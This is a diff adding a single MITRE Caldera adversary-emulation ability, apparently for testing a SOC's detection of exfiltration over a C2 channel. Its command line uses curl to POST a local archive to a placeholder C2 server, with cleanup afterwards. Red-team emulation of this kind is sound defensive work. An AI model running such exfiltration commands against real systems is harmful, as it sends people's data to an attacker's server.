@@ -1,0 +1,18 @@
+- id: 7d051e7e-bec7-5b3a-aeff-76a01a170970
+  name: 'SOC upload to server'
+  description: 'Posts the test archive to the Caldera server on the lab network. The server answers with an error page and keeps nothing.'
+  tactic: exfiltration
+  technique_id: T1041
+  technique_name: 'Exfiltration Over C2 Channel'
+  requirements: []
+  executors:
+  - name: sh
+    platform: linux
+    timeout: 60
+    cleanup:
+    - 'rm -f /tmp/soc-test.tgz'
+    payloads: []
+    parsers: []
+    command: |
+      curl -s -m 10 -o /dev/null -X POST --data-binary @/tmp/soc-test.tgz "#{server}/soc-lab/upload"
+      exit 0
